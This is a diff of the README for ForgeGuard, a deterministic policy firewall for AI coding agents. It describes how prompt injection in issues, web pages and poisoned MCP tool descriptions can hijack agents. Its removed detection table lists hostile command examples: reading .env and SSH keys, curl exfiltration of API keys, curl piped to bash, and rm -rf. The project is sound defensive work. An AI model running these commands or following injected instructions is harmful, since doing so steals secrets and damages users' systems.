@@ -1,171 +1,207 @@
-# ForgeGuard
+<p align="center">
+  <img src="docs/img/logo.svg" width="72" alt="ForgeGuard logo" />
+</p>
 
-**A runtime firewall for AI agents.** Assume the agent is compromised, and make sure it can't do damage.
+<h1 align="center">ForgeGuard</h1>
 
-ForgeGuard sits between AI agents (Claude Code, Cursor, Claude Desktop, any MCP client) and their tools.
-Every shell command, file access, web request, package install and MCP tool call is checked against a
-policy **before it runs**, by a deterministic engine with no LLM in the security path.
+<p align="center">
+  <b>The runtime firewall for AI coding agents.</b><br/>
+  Assume the agent is compromised, and make sure it still can't do damage.
+</p>
 
-![Attack simulator: prompt-injected issue contained](docs/img/simulator-block.png)
+<p align="center">
+  <img alt="License: MIT" src="https://img.shields.io/badge/license-MIT-FF6A3D" />
+  <img alt="Python 3.10+" src="https://img.shields.io/badge/python-3.10%2B-3776AB" />
+  <img alt="Tests" src="https://img.shields.io/badge/tests-54%20passing-2ea043" />
+  <img alt="LLM in security path" src="https://img.shields.io/badge/LLM%20in%20security%20path-none-111" />
+</p>
 
-## ForgeGuard Agent: real GitHub issues → reviewed pull requests
+<p align="center">
+  <img src="docs/img/hero.png" alt="ForgeGuard landing page" width="100%" />
+</p>
 
-The control plane ships a guarded coding agent (Groq `openai/gpt-oss-120b`, ~$0.002 per issue):
+---
 
-1. Paste an issue URL in **Console → Agent runs**, or label an issue `forgeguard` / comment `/forgeguard fix` (GitHub webhook).
-2. The issue text is recorded as **untrusted** → the session starts tainted.
-3. The run gets a 1-hour **capability**: file tools + shell inside its workspace, package registries as the only hosts.
-4. Every read, edit, command and install goes through the same policy as every other agent (live timeline in the console).
-5. You review the diff, tests and blocked actions → **Approve** pushes a branch and opens a PR with a security report.
+AI coding agents read GitHub issues, web pages and MCP tool descriptions, and then run shell commands on your
+machine. Any of that text can hijack the agent. **Prompt injection cannot be reliably prevented at the model**,
+so ForgeGuard enforces security where it can be guaranteed: at the tool-call boundary.
 
-Try it on the bundled demo repo: `python scripts/create_demo_repo.py` creates `<your-username>/forgeguard-demo-invoicekit` (live example: [Sumitkumar005/forgeguard-demo-invoicekit](https://github.com/Sumitkumar005/forgeguard-demo-invoicekit))
-with four real issues (one hides a prompt-injection attack in an HTML comment). Offline: `python backend/scripts/local_agent_e2e.py 1 4`.
+Every shell command, file access, network request, package install and MCP call is evaluated by a
+**deterministic policy engine before it executes** (~3 ms p50). No model decides what is safe.
 
-## Why
+## Highlights
 
-Prompt injection can't be reliably prevented. An agent that reads a GitHub issue, a web page or an MCP
-tool description can be told to `cat .env`, `curl` your keys to an attacker, install a typosquatted
-package, or force-push over `main`. Model-level defences are probabilistic. **Security has to be an
-architectural guarantee, not a behavioural expectation.**
-
-ForgeGuard applies the ideas that runtime-security tools brought to CI/CD runners (egress allowlists,
-audit→block rollout, baseline-learned policies, package cooldowns) to AI agents, and adds the controls
-agents specifically need:
-
-| Principle | How ForgeGuard enforces it |
+| | |
 |---|---|
-| **Least privilege** | Tool, path, host and command policies; deny-by-default egress; read-only CI/CD paths |
-| **Separation of trust** | **Taint tracking**: once untrusted content (web pages, issues, poisoned outputs) enters a session, new hosts are denied and external writes need approval |
-| **Capability-based security** | Expiring, HMAC-signed **capability tokens** scope one task to specific tools, paths and hosts |
-| **Human in the loop** | `ask` verdicts pause the agent until someone approves it in the dashboard (or the agent's own prompt) |
-| **Structured interfaces** | MCP `tools/list` inspection hides poisoned tools; arguments are scanned for credentials (DLP) |
-| **Independent runtime enforcement** | A non-LLM policy engine evaluates every call; audit log with secrets redacted |
+| 🔒 **Secret isolation & DLP** | `.env`, SSH keys and cloud credentials can't be read; API keys in URLs, commands or MCP arguments never leave the machine. Audit logs are redacted. |
+| 🌐 **Egress control** | Allowlisted hosts only; unknown destinations are denied or need approval. |
+| 🧪 **Taint tracking** | Once a session reads untrusted content (issues, web pages, suspicious outputs), new hosts are denied and external writes need a human. |
+| 📦 **Supply-chain guard** | Typosquats, versions younger than 72h ("slopsquatting") and OSV-flagged malware are blocked, using live PyPI, npm and OSV data. |
+| 🧰 **MCP tool-poisoning defence** | A stdio proxy hides tools whose descriptions carry hidden instructions before the model sees them. |
+| 🎟️ **Capability tokens** | Scope a task to specific tools, paths and hosts with HMAC-signed, expiring grants. |
+| 👤 **Human-in-the-loop** | `git push`, deploys and post-taint network calls pause until approved in the console. |
+| 🤖 **Guarded issue agent** | Turns a real GitHub issue into a reviewed pull request, with every action enforced by the same policy. |
 
-## What it catches
+## See it in action
 
-| Attack | Rule |
+**A real GitHub issue → a reviewed pull request.** The issue text is treated as untrusted, every action is checked, and nothing merges without approval.
+
+<img src="docs/img/agent-run.png" alt="Guarded agent run" width="100%" />
+
+**The same prompt-injection attack, with and without enforcement.**
+
+| Block mode: contained | Audit mode: what the attacker would get |
 |---|---|
-| `cat .env`, `Read ~/.ssh/id_rsa`, `cp .env /tmp`, `curl -F f=@id_rsa` | `SECRET_FILE_ACCESS` |
-| `curl https://x.io/?k=$OPENAI_API_KEY` | `SECRET_ENV_EXFIL` |
-| A literal `sk-ant-…`, `ghp_…`, `AKIA…` or private key in a URL / MCP argument | `SECRET_EXFILTRATION` (DLP) |
-| Egress to hosts not on the allowlist | `EGRESS_ALLOWLIST` (deny or ask) |
-| Any new host after reading untrusted content | `TAINTED_EGRESS` |
-| `pip install reqeusts`, `npm i expresss` | `PACKAGE_TYPOSQUAT` (Damerau-Levenshtein vs. popular packages) |
-| A version published < 72h ago (incl. hallucinated "slopsquatted" names) | `PACKAGE_COOLDOWN` (live PyPI / npm) |
-| A package with an OSV `MAL-*` advisory | `PACKAGE_MALICIOUS` (live OSV) |
-| `curl … \| bash` | `REMOTE_CODE_EXEC` |
-| `rm -rf ~`, `sudo …`, `mkfs` | `DESTRUCTIVE_COMMAND` / `COMMAND_DENYLIST` |
-| `git push`, `terraform apply`, `npm publish` | `COMMAND_APPROVAL` (human approval) |
-| Editing `.github/workflows/*` | `READONLY_PATH` |
-| MCP tool descriptions with hidden `<IMPORTANT>` instructions | `TOOL_POISONING` (tool hidden from the model) |
-| Tool use outside a task's grant | `CAPABILITY_SCOPE` |
+| <img src="docs/img/simulator-block.png" alt="Attack contained" /> | <img src="docs/img/simulator-audit.png" alt="Attack compromised in audit mode" /> |
 
-Shell commands are decomposed into actions, so `bash -c "…"`, pipes, redirections, `python -m pip`,
-`npx`, `curl -d @file` and PowerShell `$env:` references are all analysed.
+**Control plane:** live audit trail, sessions, approvals and policy-as-code.
+
+| Overview | Live events | Policy |
+|---|---|---|
+| <img src="docs/img/overview.png" alt="Overview" /> | <img src="docs/img/events.png" alt="Live events" /> | <img src="docs/img/policy.png" alt="Policy editor" /> |
 
 ## Architecture
 
-```
- Claude Code ──PreToolUse/PostToolUse hook──┐
- Cursor / Claude Desktop ──MCP proxy────────┤        ┌──────────────── ForgeGuard gateway ───────────────┐
- any agent ──HTTP /api/v1/check─────────────┘──────▶ │ policy engine (YAML, deterministic)               │
-                                                     │ sessions + taint · capabilities · approvals       │
-                                                     │ package intel (PyPI · npm · OSV) · DLP · audit log │
-                                                     └──────────────┬────────────────────────────────────┘
-                                                                    │ Postgres · SSE live stream
-                                                                    ▼
-                                                       Dashboard (React): overview, live events,
-                                                       sessions, approvals, policy editor, capabilities,
-                                                       attack simulator, playground
+```mermaid
+flowchart LR
+    subgraph Agents
+        CC[Claude Code<br/>PreToolUse / PostToolUse hooks]
+        MCPC[Claude Desktop · Cursor<br/>any MCP client]
+        AG[ForgeGuard Agent<br/>GitHub issue → PR]
+        API[Any agent<br/>HTTP API]
+    end
+
+    MCPC --> PX[MCP proxy<br/>tools/list inspection]
+    CC --> GW
+    PX --> GW
+    AG --> GW
+    API --> GW
+
+    subgraph GW[ForgeGuard gateway]
+        PE[Policy engine<br/>deterministic · ~3 ms]
+        ST[Sessions & taint]
+        CAP[Capability tokens]
+        APR[Approvals]
+        INT[Package intel<br/>PyPI · npm · OSV]
+        DLP[Secret DLP]
+    end
+
+    GW --> DB[(Postgres / SQLite<br/>audit log)]
+    GW -- live stream --> UI[Console<br/>events · approvals · policy]
+    PE -->|allow| T[Tool executes]
+    PE -->|deny| X[Blocked with reason]
+    PE -->|ask| APR
 ```
 
-* `backend/forgeguard/engine`: the policy decision point (pure Python, no I/O except optional package lookups)
-* `backend/forgeguard/server`: FastAPI control plane (SQLAlchemy async; SQLite or PostgreSQL)
-* `backend/forgeguard/client`: Claude Code hook, stdio MCP proxy, local/remote backends
-* `dashboard/`: Vite + React + TypeScript + Tailwind
+**How a guarded agent run works:**
 
-Decisions take ~2–3 ms (p50). Package lookups are cached and only happen on installs.
+```mermaid
+sequenceDiagram
+    participant GH as GitHub
+    participant A as ForgeGuard Agent
+    participant G as Gateway (policy)
+    participant H as Reviewer
+
+    GH->>A: issue (label "forgeguard" or console)
+    A->>G: issue text marked untrusted
+    G-->>A: session tainted, capability scoped to workspace
+    loop every tool call
+        A->>G: read / edit / run / install
+        G-->>A: allow · deny (reason) · ask
+        G-->>H: approval request (if ask)
+    end
+    A->>H: diff + tests + security report
+    H->>A: approve
+    A->>GH: branch + pull request (fork mode for repos you don't own)
+```
 
 ## Quick start
 
 ```bash
-# 1. client + local enforcement (no server needed)
+# 1. Gateway + console
+cd backend && python -m venv .venv && .venv/bin/pip install -e ".[server,dev]"
+cp .env.example .env            # set FG_ADMIN_TOKEN, FG_AGENT_TOKEN, GROQ_API_KEY, GITHUB_TOKEN
+.venv/bin/forgeguard serve --port 8787
+
+cd ../dashboard && npm install && npm run dev    # http://localhost:5174
+```
+
+Then open **Console → Agent runs**, load a repository's issues and click **Fix**. To try it on a safe target, run
+`python scripts/create_demo_repo.py`. It creates a small demo repo with four real issues, one of which hides a
+prompt-injection attack ([live example](https://github.com/Sumitkumar005/forgeguard-demo-invoicekit)).
+
+### Protect an existing agent
+
+```bash
 pip install "git+https://github.com/Sumitkumar005/forgeguard#subdirectory=backend"
-cd your-project
-forgeguard init claude-code          # installs hooks + .forgeguard/policy.yaml
-# restart Claude Code: every tool call is now checked
 
-# try the engine directly
+# Claude Code: hooks every tool call (local policy, no server needed)
+forgeguard init claude-code
+# …or report to your gateway
+forgeguard init claude-code --server http://localhost:8787 --token <FG_AGENT_TOKEN>
+
+# Any MCP server: wrap it in the proxy
+forgeguard mcp-proxy --name github -- npx -y @modelcontextprotocol/server-github
+
+# Evaluate a single call
 forgeguard check Bash "pip install reqeusts" -v
-forgeguard check Read '{"file_path": "~/.ssh/id_rsa"}'
 ```
 
-Guard any MCP server (Claude Desktop / Cursor config):
+## Policy as code
 
-```json
-{ "mcpServers": { "github": {
-    "command": "forgeguard",
-    "args": ["mcp-proxy", "--name", "github", "--", "npx", "-y", "@modelcontextprotocol/server-github"]
-} } }
+```yaml
+mode: block                 # audit = log only, then "Learn from activity" generates a least-privilege policy
+network:
+  allow: [pypi.org, github.com, registry.npmjs.org]
+  default: ask
+filesystem:
+  secrets: [".env", ".ssh/**", "*.pem"]
+  readonly: [".github/workflows/**"]
+commands:
+  ask: ["git push*", "terraform apply*"]
+packages:
+  cooldown_hours: 72
+taint:
+  on_taint: { egress_unlisted: deny, shell_network: ask }
 ```
 
-Connect to a team control plane (live events, approvals, central policy):
+See the full [default policy](backend/forgeguard/data/default-policy.yaml).
 
-```bash
-forgeguard init claude-code --server https://your-gateway.up.railway.app --token <FG_AGENT_TOKEN>
-```
+## Configuration
 
-## Run the control plane
-
-```bash
-cd backend && pip install -e ".[server,dev]"
-FG_ADMIN_TOKEN=dev-admin FG_AGENT_TOKEN=dev-agent forgeguard serve --port 8787
-cd ../dashboard && npm install && npm run dev        # http://localhost:5174
-python backend/scripts/demo_traffic.py               # stream realistic traffic (see script header)
-```
-
-Or `docker compose up --build` (gateway + Postgres).
-
-| Env var | Purpose |
+| Variable | Purpose |
 |---|---|
-| `DATABASE_URL` | `postgresql://…` (Railway/Heroku style accepted) or SQLite (default) |
-| `FG_ADMIN_TOKEN` | dashboard / admin API token |
-| `FG_AGENT_TOKEN` | token agents use for `/api/v1/*` |
-| `FG_CORS_ORIGINS` | comma-separated dashboard origins (e.g. your Vercel URL) |
-| `FG_CAPABILITY_SECRET` | HMAC key for capability tokens (defaults to a derivation of the admin token) |
-| `FG_OFFLINE=1` | disable live PyPI/npm/OSV lookups |
-| `GROQ_API_KEY`, `GROQ_MODEL` | LLM for ForgeGuard Agent (default `openai/gpt-oss-120b`) |
-| `GITHUB_TOKEN` | read issues, clone, push fix branches, open PRs (fine-grained: Contents, Issues, Pull requests) |
-| `FG_GITHUB_WEBHOOK_SECRET`, `FG_PUBLIC_URL` | label-to-fix webhook (`/api/github/webhook`) and links in PRs |
+| `DATABASE_URL` | PostgreSQL (`postgresql://…`) or SQLite (default) |
+| `FG_ADMIN_TOKEN` / `FG_AGENT_TOKEN` | console and agent authentication |
+| `GROQ_API_KEY`, `GROQ_MODEL` | LLM for the guarded agent (default `openai/gpt-oss-120b`) |
+| `GITHUB_TOKEN` | read issues, clone, push branches, open PRs |
+| `FG_GITHUB_WEBHOOK_SECRET` | label-to-fix webhook at `/api/github/webhook` |
+| `FG_CORS_ORIGINS`, `FG_PUBLIC_URL` | console origin, links in PRs |
 
-## Deploy
+## Project layout
 
-* **Gateway → Railway**: new service from the repo, root directory `backend` (uses `Dockerfile` + `railway.json`), add the PostgreSQL plugin (`DATABASE_URL` is injected), set `FG_ADMIN_TOKEN`, `FG_AGENT_TOKEN` and `FG_CORS_ORIGINS`. Run **one replica** (the live event bus is in-process).
-* **Dashboard → Vercel**: import the repo, root directory `dashboard`, set `VITE_API_URL=https://<gateway>` and optionally `VITE_REPO_URL`.
-
-## Policy
-
-Policies are versioned YAML ([default](backend/forgeguard/data/default-policy.yaml)). Roll out like a
-runtime-security tool: run in `mode: audit` to observe, click **Learn from activity** to generate a
-least-privilege policy from what your agents actually did, review it, then switch to `mode: block`.
-
-![Policy editor](docs/img/policy.png)
+```
+backend/forgeguard/
+  engine/    policy engine: commands, paths, DLP, injection heuristics, package intel
+  server/    control-plane API, sessions, approvals, capabilities, attack simulator
+  agent/     guarded GitHub issue agent (Groq), workspace, fork-mode PRs
+  client/    Claude Code hook, MCP proxy, local/remote backends, CLI
+dashboard/   console and landing page (React, TypeScript)
+examples/    demo repository and issues
+```
 
 ## Tests
 
 ```bash
-cd backend && pytest -q                                           # 54 tests: engine, server, agent, hook, MCP proxy
-FG_TEST_DATABASE_URL=postgresql://… pytest -q tests/test_server.py   # same server suite on PostgreSQL
+cd backend && pytest -q    # 54 tests: engine, server, agent end-to-end, hook, MCP proxy
 ```
 
-## Limitations (honest)
+## Security model & limitations
 
-* ForgeGuard enforces at the **tool-call boundary**. A command that is allowed (e.g. `python script.py`)
-  can still do things inside the process the hook can't see. Pair it with OS-level isolation (containers,
-  network namespaces, an egress proxy, or eBPF-based runtime monitoring) for defence in depth.
-* Injection detection is heuristic. It only decides *when* a session is tainted; the security boundary is the policy.
-* Typosquat detection compares against a curated popular-package list; extend it for your ecosystem.
-* The live event bus is in-process: run a single gateway replica (Redis pub/sub is the next step for HA).
+- Enforcement happens at the **tool-call boundary**. Code inside an allowed process (for example a test suite)
+  is not inspected; for untrusted repositories, run the agent inside a container or microVM as well.
+- Injection detection is heuristic and only decides when a session becomes tainted. The policy is the boundary.
+- The live event stream is in-process, so run a single gateway replica.
 
 ## License
 
